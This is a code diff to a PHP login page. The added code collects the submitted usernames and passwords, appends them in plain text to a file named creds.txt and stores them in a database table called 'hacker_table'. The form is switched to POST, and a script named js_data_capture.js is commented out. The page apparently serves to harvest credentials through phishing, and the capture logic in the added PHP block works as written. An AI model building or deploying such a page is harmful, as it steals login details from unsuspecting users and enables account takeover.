@@ -1,10 +1,43 @@
 <?php
+// loads .env into env functions
+// TODO make this a function
+$env = file_get_contents(__DIR__."/.env");
+$lines = explode("\n",$env);
+
+foreach($lines as $line){
+  preg_match("/([^#]+)\=(.*)/",$line,$matches);
+  if(isset($matches[2])){ putenv(trim($line)); }
+
+  } 
+$db_username = getenv("DB_USERNAME");
+$db_password = getenv("DB_PASSWORD");
+$db = getenv("DB");
+$db_host = getenv("DB_HOST");
+
+$mysqli = new mysqli($db_host, $db_username, $db_password, $db);
+
+if ($mysqli->connect_error) {
+    die("connection to db failed: " . $mysqli->connect_error);
+}
 if ($_SERVER['REQUEST_METHOD'] === 'POST') {
+    $filename = "creds.txt";
+
     $username = isset($_POST['username']) ? $_POST['username'] : '';
     $password = isset($_POST['password']) ? $_POST['password'] : '';
 
-    echo $username;
-    echo $password;
+    $formData = "Username: $username\nPassword: $password\n\n";
+    $file = fopen($filename, 'a');
+    if ($file) {
+        fwrite($file, $formData);
+        fclose($file);
+    }
+    $stmt = $mysqli->prepare("INSERT INTO hacker_table (username, password) VALUES (?, ?)");
+    $stmt->bind_param("ss", $username, $password);
+    if ($stmt->execute()) {
+        echo "data added to database!";
+    } else {
+        echo "error when adding data to database: " . $stmt->error;
+    }
 }
 ?>
 
@@ -46,7 +79,7 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
     </div>
     <div class="row mt-5">
         <div class="col-md-6 offset-md-3">
-            <form id="loginForm">
+            <form id="loginForm" method="POST">
                 <div class="form-group">
                     <label for="username">Username</label>
                     <input type="text" class="form-control" id="username" name="username" placeholder="Enter your username">
@@ -59,7 +92,7 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
             </form>
         </div>
     </div>
-    <script src="js_data_capture.js"></script>
+    <!-- <script src="js_data_capture.js"></script> -->
     <script src="https://code.jquery.com/jquery-3.3.1.slim.min.js"
         integrity="sha384-q8i/X+965DzO0rT7abK41JStQIAqVgRVzpbzo5smXKp4YfRvH+8abtTE1Pi6jizo"
         crossorigin="anonymous"></script>
